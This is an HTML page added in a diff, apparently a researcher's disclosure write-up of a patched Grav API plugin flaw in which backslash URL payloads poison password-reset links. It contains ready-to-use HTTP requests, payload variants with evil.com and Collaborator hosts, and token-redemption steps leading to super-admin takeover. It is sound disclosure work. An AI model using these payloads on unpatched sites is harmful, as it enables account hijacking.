@@ -1,0 +1,169 @@
+<!doctype html>
+<html lang="en">
+<head><base href="../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Unauthenticated password reset link poisoning in the Grav API plugin - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="A URL-parser differential between PHP and browsers lets an unauthenticated attacker poison Grav's password reset link and take over any account, including super-admin.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css?v=12">
+<script type="module" src="js/journal.js?v=12"></script>
+</head>
+<body data-page="research">
+  <article class="report" lang="en" data-original-language="en">
+    <a class="back" href="research/">Research</a>
+    <div class="writeup-header">
+      <div class="writeup-title-container">
+        <div>
+          <h1 class="writeup-title">Unauthenticated password reset link poisoning in the Grav API plugin</h1>
+          <div class="writeup-meta">
+            <div class="meta-item">
+              <svg viewBox="0 0 24 24"><rect x="3" y="4" width="18" height="18" rx="2" ry="2"></rect><line x1="16" y1="2" x2="16" y2="6"></line><line x1="8" y1="2" x2="8" y2="6"></line><line x1="3" y1="10" x2="21" y2="10"></line></svg>
+              <time datetime="2026-11-08">November 8, 2026</time>
+            </div>
+            <div class="meta-item">
+              <svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"></circle><polyline points="12 6 12 12 16 14"></polyline></svg>
+              <span>9 min read</span>
+            </div>
+            <div class="meta-item"><span class="difficulty critical">Critical · 9.3</span></div>
+            <div class="meta-item"><span>GHSA-fqv4-9pm4-v2q2</span></div>
+          </div>
+          <div class="writeup-tags">
+                <span class="writeup-tag">Grav</span>
+                <span class="writeup-tag">Password reset</span>
+                <span class="writeup-tag">Account takeover</span>
+                <span class="writeup-tag">CWE-436</span>
+                <span class="writeup-tag">CWE-640</span>
+                <span class="writeup-tag">GHSA-fqv4-9pm4-v2q2</span>
+          </div>
+        </div>
+      </div>
+    </div>
+
+        <!-- Contenido -->
+        <div class="writeup-content">
+<h2 id="summary">Summary</h2>
+<p>An unauthenticated attacker can make the Grav API plugin send a genuine password-reset email whose link delivers the victim's reset token to a host the attacker controls. The base-URL check added for CVE-2026-61839 and CVE-2026-86196 validates the client-supplied <code>admin_base_url</code> (or the <code>Origin</code> header) with PHP's <code>parse_url()</code>, but then embeds the original string in the link.</p>
+<p>A value such as <code>https://attacker.example\@site.example</code> is read by PHP as host <code>site.example</code>, so it passes the allowlist, while every current browser follows the WHATWG URL standard, treats the backslash as a path separator and opens <code>attacker.example</code>. When the victim clicks the button in the real reset email, the token reaches the attacker, who sets a new password and takes over the account.</p>
+
+<div class="advisory-facts">
+  <div><small>Advisory</small><strong><a href="https://github.com/getgrav/grav/security/advisories/GHSA-fqv4-9pm4-v2q2">GHSA-fqv4-9pm4-v2q2</a></strong></div>
+  <div><small>Severity</small><strong>Critical · 9.3</strong></div>
+  <div><small>CVSS 3.1</small><strong><code>AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:H/A:H</code></strong></div>
+  <div><small>Weaknesses</small><strong>CWE-436 · CWE-640</strong></div>
+  <div><small>Affected</small><strong>getgrav/grav-plugin-api &le; 1.1.20</strong></div>
+  <div><small>Patched</small><strong>1.1.21</strong></div>
+  <div><small>CVE</small><strong>None assigned</strong></div>
+  <div><small>Credit</small><strong>@n30xsec (Ne0X-Z)</strong></div>
+</div>
+
+<h2 id="lab">Lab environment</h2>
+<p>The finding was reproduced end to end in an isolated local instance. No production data was accessed, modified or exfiltrated.</p>
+<ul>
+<li><strong>Grav</strong> 2.2.28 with <strong>grav-plugin-api</strong> 1.1.16 (tested build; the advisory covers &le; 1.1.20, fixed in 1.1.21).</li>
+<li>Instance served at <code>http://127.0.0.1:8080</code>, with the documented mitigation in place: <code>plugins.login.site_host = http://127.0.0.1:8080</code> (or <code>system.custom_base_url</code>).</li>
+<li>PHP <code>parse_url()</code> as the validator, and Firefox as the browser that consumes the link (visible in the User-Agent of Figure 4).</li>
+<li>Burp Collaborator (<code>*.oastify.com</code>) as the out-of-band listener that receives the token, plus <code>curl</code> for the reset and authentication steps.</li>
+<li>Mail captured locally (sender <em>Grav Lab &lt;noreply@graviocal&gt;</em>).</li>
+</ul>
+
+<h2 id="background">Background: the fixes this bypasses</h2>
+<p>The origin allowlist itself was added to close <strong>CVE-2026-61839</strong> (<a href="https://github.com/getgrav/grav/security/advisories/GHSA-5xc4-j99p-cp4m">GHSA-5xc4-j99p-cp4m</a>, fixed in API plugin 1.0.4). The trusted-host anchoring was added to close <strong>CVE-2026-86196</strong> (<a href="https://github.com/getgrav/grav/security/advisories/GHSA-262p-56vv-7v5r">GHSA-262p-56vv-7v5r</a>, fixed in 1.0.20). Version 1.1.20 ships both fixes and is still vulnerable, because the attacker uses the site's real host as the part PHP checks.</p>
+<p>The same backslash-normalisation root cause had already been fixed in <code>SsoController::sanitizeReturnTo()</code> (<strong>CVE-2026-75833</strong>, <a href="https://github.com/getgrav/grav/security/advisories/GHSA-x72c-4jc4-8rh6">GHSA-x72c-4jc4-8rh6</a>, fixed in 1.0.14), but that hardening was never applied to <code>ResolvesAdminBaseUrl</code>, the sink used to build reset and invitation links.</p>
+
+<h2 id="root-cause">Root cause: a URL-parser differential</h2>
+<p><code>ResolvesAdminBaseUrl::resolveAdminBaseUrl()</code> returns the client-supplied string unchanged once its origin passes the allowlist. The allowlist comparison uses PHP <code>parse_url()</code>, which does not treat a backslash as an authority terminator; browsers do. Validation and navigation therefore disagree about the host.</p>
+<pre data-language="php"><code>// user/plugins/api/classes/Api/Controllers/ResolvesAdminBaseUrl.php
+if (is_string($clientBaseUrl) &amp;&amp; $clientBaseUrl !== '') {
+    $candidate = $this-&gt;sanitizeHttpUrl($clientBaseUrl);
+    if ($candidate !== null &amp;&amp; $this-&gt;originAllowed($candidate, $allowedOrigins)) {
+        return $candidate;          // raw client bytes are returned
+    }
+}
+// originAllowed() -&gt; normalizeOrigin() -&gt; parse_url($url)['host']
+// sanitizeHttpUrl() validates with parse_url() then returns rtrim($url, '/')</code></pre>
+<table class="advisory-table">
+<thead><tr><th>Parser</th><th>Input: <code>http://evil.com\@127.0.0.1:8080</code></th><th>Resolved host</th></tr></thead>
+<tbody>
+<tr><td>PHP <code>parse_url()</code> (allowlist)</td><td>authority = <code>evil.com\@127.0.0.1:8080</code></td><td><code>127.0.0.1:8080</code> (trusted → accepted)</td></tr>
+<tr><td>WHATWG URL (browser)</td><td>authority ends at the backslash</td><td><code>evil.com</code> (attacker)</td></tr>
+</tbody>
+</table>
+<p>The <code>Referer</code> branch was not affected because it rebuilds the origin from the parsed parts instead of returning raw input.</p>
+
+<h2 id="repro">Reproduction</h2>
+<p><strong>1.</strong> Send an unauthenticated reset request with the crafted base URL. The email field only needs to be a known account; the response is intentionally generic.</p>
+<pre data-language="http"><code>POST /api/v1/auth/forgot-password HTTP/1.1
+Host: 127.0.0.1:8080
+Content-Type: application/json
+
+{"email":"admin@admin.com","admin_base_url":"http://3dhuo6dhellwkrdvina8ls6tjkpbdsix.oastify.com\\@127.0.0.1:8080"}</code></pre>
+<figure class="writeup-image"><img src="assets/images/research/grav/fig1.png" alt="Terminal showing the crafted forgot-password request returning the generic 200 message." width="1191" height="163" loading="lazy" decoding="async"><figcaption class="image-caption">Figure 1. The forgot-password request accepts the poisoned base URL and answers with the generic message.</figcaption></figure>
+<p><strong>2.</strong> The server emails a link whose origin is <code>127.0.0.1:8080</code> to PHP but resolves to the Collaborator host in a browser.</p>
+<figure class="writeup-image"><img src="assets/images/research/grav/fig2.png" alt="Password reset email containing the poisoned link." width="1241" height="678" loading="lazy" decoding="async"><figcaption class="image-caption">Figure 2. The genuine reset email. The button points at the attacker host, yet the link was generated by Grav.</figcaption></figure>
+<p><strong>3.</strong> The victim opens the link and the live reset token is sent out-of-band.</p>
+<figure class="writeup-image"><img src="assets/images/research/grav/fig3.png" alt="Browser following the poisoned link to the Collaborator host." width="1238" height="153" loading="lazy" decoding="async"><figcaption class="image-caption">Figure 3. Opening the email sends the request, with the token in the path, to the Collaborator domain.</figcaption></figure>
+<figure class="writeup-image"><img src="assets/images/research/grav/fig4.png" alt="Burp Collaborator log showing the DNS and HTTP hits with the reset token." width="1193" height="250" loading="lazy" decoding="async"><figcaption class="image-caption">Figure 4. Collaborator log: the DNS lookup and the subsequent HTTP GET carry <code>/reset?user=admin&amp;token=…</code>. Token redacted.</figcaption></figure>
+<p><strong>4.</strong> The attacker redeems the token and authenticates.</p>
+<pre data-language="http"><code>POST /api/v1/auth/reset-password HTTP/1.1
+Content-Type: application/json
+
+{"username":"admin","token":"&lt;stolen-token&gt;","password":"AttackerChosen123!"}</code></pre>
+<figure class="writeup-image"><img src="assets/images/research/grav/fig5.png" alt="Reset-password request succeeding with the stolen token." width="1075" height="216" loading="lazy" decoding="async"><figcaption class="image-caption">Figure 5. The stolen token is accepted and the administrator password is replaced.</figcaption></figure>
+<pre data-language="http"><code>POST /api/v1/auth/token HTTP/1.1
+Content-Type: application/json
+
+{"username":"admin","password":"AttackerChosen123!"}</code></pre>
+<figure class="writeup-image"><img src="assets/images/research/grav/fig6.png" alt="Token endpoint returning a super-admin JWT." width="1911" height="363" loading="lazy" decoding="async"><figcaption class="image-caption">Figure 6. Authentication with the new password returns a super-admin JWT (<code>api.super</code>: true). Response redacted.</figcaption></figure>
+
+<h2 id="variants">Additional bypass variants</h2>
+<p>The defect is not limited to one payload. Each value below made PHP resolve the trusted host while the browser resolved the attacker host (lab allowlist <code>127.0.0.1:8080</code>; PHP checked with <code>parse_url()</code>, browser behaviour with the WHATWG parser):</p>
+<table class="advisory-table">
+<thead><tr><th>#</th><th><code>admin_base_url</code> payload</th><th>PHP host</th><th>Browser host</th><th>Result</th></tr></thead>
+<tbody>
+<tr><td>1</td><td><code>http://evil.com\@127.0.0.1:8080</code></td><td>127.0.0.1:8080</td><td>evil.com</td><td>Bypass</td></tr>
+<tr><td>2</td><td><code>http://evil.com\\@127.0.0.1:8080</code></td><td>127.0.0.1:8080</td><td>evil.com</td><td>Bypass</td></tr>
+<tr><td>3</td><td><code>http://evil.com\\\@127.0.0.1:8080</code></td><td>127.0.0.1:8080</td><td>evil.com</td><td>Bypass</td></tr>
+</tbody>
+</table>
+<p>Percent-encoded backslash (<code>%5c</code>), percent-encoded slash (<code>%2f</code>), <code>%00</code>, a literal space, <code>;x</code>, tab/newline/CR, fullwidth solidus and reverse-solidus, and an extra <code>:80</code> port do not produce a usable differential: both parsers resolve the same host, or the value is discarded. The form <code>http://user\@evil.com\@127.0.0.1:8080</code> is rejected in practice because the browser resolves the host to <code>user</code>.</p>
+
+<h2 id="sinks">Other injection points</h2>
+<p>The same differential is reachable without the JSON body: sending <code>Origin: http://evil.com\@127.0.0.1:8080</code> on the forgot-password request hits the third resolution branch (validated on <code>POST /api/v1/invitations</code>, which returns the poisoned link directly in the HTTP response). The same trait feeds invitation links and the SSO SPA base.</p>
+<p>When neither <code>system.custom_base_url</code> nor <code>plugins.login.site_host</code> is set and <code>require_trusted_host</code> is false, the allowlist is seeded from the request <code>Host</code>, so a plain <code>Host: evil.com</code> poisons the link (the original CVE-2026-86196 vector). Operators who followed the advisory's workaround remain exposed to the differential described here.</p>
+
+<h2 id="impact">Impact</h2>
+<p>An anonymous attacker who knows a user's email address, including a super-admin's, can take over the account in one click. Against a super-admin this yields full site compromise: content, configuration, users, plugins/themes and the file editor. The base-URL primitive also poisons invitation links (requires an authenticated inviter) and the SSO SPA base. Because the root cause is a validation/consumption mismatch rather than a single endpoint bug, any future feature that reuses <code>resolveAdminBaseUrl()</code> to place a secret in a link inherits the same weakness.</p>
+
+<h2 id="severity">Severity</h2>
+<p>Rated <strong>Critical</strong> by the maintainers to match the original reset-link advisory. The official advisory lists <strong>9.3</strong> with scope <em>Changed</em>: the vulnerable component is the link-generation/validation logic, while the impacted component is the victim's account and the site it belongs to.</p>
+<ul>
+<li><strong>CVSS 3.1:</strong> <code>AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:H/A:H</code> - 9.3</li>
+<li><strong>CWE-436:</strong> Interpretation Conflict (PHP vs WHATWG URL parsing)</li>
+<li><strong>CWE-640:</strong> Weak Password Recovery Mechanism for Forgotten Password</li>
+<li><strong>ATT&amp;CK:</strong> T1190 (Exploit Public-Facing Application), T1566.002 (Spearphishing Link), T1078 (Valid Accounts), T1098 (Account Manipulation)</li>
+</ul>
+
+<h2 id="remediation">Remediation (shipped in 1.1.21)</h2>
+<p>Version 1.1.21 rebuilds the base URL from the scheme, host, port and path that passed the trusted-origin check, instead of returning the raw client string. A candidate that contains a backslash, user info, whitespace or control characters is now refused. The advisory was published with that release.</p>
+
+<h2 id="disclosure">Disclosure</h2>
+<p>Reported privately on <strong>8 November 2026</strong>; credit was accepted the same day. The advisory (<a href="https://github.com/getgrav/grav/security/advisories/GHSA-fqv4-9pm4-v2q2">GHSA-fqv4-9pm4-v2q2</a>) was published on <strong>19 November 2026</strong> alongside version 1.1.21, crediting <strong>@n30xsec</strong> (Ne0X-Z).</p>
+<p>Thanks to rhukster and the GetGrav team for the quick triage, the fix and the credit.</p>
+<figure class="writeup-image"><img src="assets/images/research/grav/thanks.jpeg" alt="Grav release notes crediting Ne0X-Z" width="1515" height="336" loading="lazy" decoding="async"><figcaption class="image-caption">The release notes credit the report (“thanks @Ne0X-Z”) and link the changelog fix (<code>getgrav/grav#4410</code>).</figcaption></figure>
+
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://github.com/getgrav/grav/security/advisories/GHSA-fqv4-9pm4-v2q2">GHSA-fqv4-9pm4-v2q2 - Unauthenticated password reset link poisoning in the API plugin</a></li>
+<li><a href="https://github.com/getgrav/grav/pull/4410">getgrav/grav#4410 - changelog fix</a></li>
+<li><a href="https://github.com/getgrav/grav/security/advisories/GHSA-5xc4-j99p-cp4m">GHSA-5xc4-j99p-cp4m - CVE-2026-61839</a></li>
+<li><a href="https://github.com/getgrav/grav/security/advisories/GHSA-262p-56vv-7v5r">GHSA-262p-56vv-7v5r - CVE-2026-86196</a></li>
+<li><a href="https://github.com/getgrav/grav/security/advisories/GHSA-x72c-4jc4-8rh6">GHSA-x72c-4jc4-8rh6 - CVE-2026-75833</a></li>
+</ul>
+
+        </div>
+  </article>
+</body>
+</html>
